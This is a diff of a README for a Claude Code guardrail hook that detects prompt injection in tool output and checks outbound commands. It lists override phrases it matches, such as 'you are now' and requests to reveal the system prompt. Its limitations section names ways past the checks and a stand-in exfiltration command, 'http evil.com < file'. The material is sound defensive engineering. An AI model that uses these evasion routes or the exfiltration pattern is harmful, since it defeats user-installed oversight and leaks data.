@@ -190,12 +190,12 @@ A web page, a README or a command's output can contain text written for the AI r
 |---|---|
 | `ai-instruction` | Phrases aimed at an AI: drop the earlier instructions, "you are now" a new assistant or mode, show or replace the system prompt, keep something from the user, "if you are" followed by an AI, run a command right now, chat-template tokens |
 | `invisible-unicode` | Unicode tag characters (hidden ASCII), bidi override characters, and runs of 3 or more zero-width characters. Single zero-width characters are normal in Persian, Indic scripts and emoji, so they do not count |
-| `hidden-html` | Text in an element styled `display:none`, `visibility:hidden`, `font-size:0`, `opacity:0`, white or transparent, or moved off screen, when that text also talks to an AI. Hidden menus and icons are everywhere, so hidden text alone does not count |
+| `hidden-html` | Text in an element with the `hidden` attribute or styled `display:none`, `visibility:hidden`, `font-size:0`, `opacity:0`, white or transparent, or moved off screen, when that text also gives an AI orders (an AI addressed by name followed by an order, or orders to drop its rules or send data). Hidden menus and collapsed tabs are everywhere, so hidden text alone does not count |
 
 On a hit the call is not blocked; the output was already read. Instead:
 
 - Claude gets one note: a header line plus one line per hit, at most 3 hits per output. It says to treat the output as data and to report it to you with the prefix `INJECTION:`.
-- One JSON line per hit goes to `~/.claude/nine-lives-injection.log`: time, tool, source (URL, path or command), check, and an 80-character snippet. Key formats are redacted and hidden tag characters are decoded so you can read them. `"log": false` switches the log off.
+- One JSON line per hit goes to `~/.claude/nine-lives-injection.log`: time, tool, source (URL, path or command), check, and an 80-character snippet. A URL is logged without its user, password and query. Key formats and `password=`, `token:` style values are redacted, and hidden tag characters are decoded so you can read them. `"log": false` switches the log off.
 
 The check scans the first 1 MB of an output and takes a few milliseconds on a 200 KB page. On ten normal pages (Node.js, MDN, the Express README, the Cloudflare blog, Arabic and Persian Wikipedia, Hacker News, python.org, the Rust blog, the Claude docs) it found nothing. Switch it off with `{"rules":{"injection":"off"}}`.
 
@@ -327,8 +327,8 @@ This is a set of guardrails, not a security audit. It catches the usual mistakes
 - The hooks fail open. If the guard crashes or gets input it cannot parse, the call is allowed.
 - `git commit` with explicit pathspecs (`git commit file -m x`) scans only the staged diff.
 - Only Bash, Read and Grep are guarded. Claude can still reach files and the shell through other tools, for example an MCP server. The injection check covers WebFetch, WebSearch, Read and Bash output, not MCP tools.
-- The injection check matches phrases and characters. Reworded orders, other languages, text in images and orders split across tool calls get through. It is a smoke alarm, not a filter.
-- `outbound` reads hosts from literal URLs in the command. A URL in a variable or file counts as unknown and warns; data sent by a script file (`python upload.py`), `nc`, `scp` or `gh` is not checked.
+- The injection check matches phrases and characters. Its phrases are narrow on purpose, so normal docs stay quiet: a new role only counts when it names an AI, assistant or mode, and a "run this command" only with a word like "now" or "silently" after it. Reworded orders, other languages, text in images and orders split across tool calls get through. It is a smoke alarm, not a filter.
+- `outbound` reads hosts from the command's target words. A URL in a variable or file counts as unknown and warns. Data piped into httpie (`http evil.com < file`), data sent by a script file (`python upload.py`), `nc`, `scp` or `gh` is not checked.
 - `allowCommands` trusts what you write. A broad pattern is a broad hole.
 - Config edits always ask, but the check reads command text. A script that writes the config (`bash fix.sh`), a path built in a way the text does not show, or a tool outside Edit, Write and Bash can still change it. The six protected rules hold against an edit of the project file. Review changes to `.claude/nine-lives.json` in pull requests.
 - If you run Claude Code with permission prompts switched off, the prompt for a config edit may not appear.
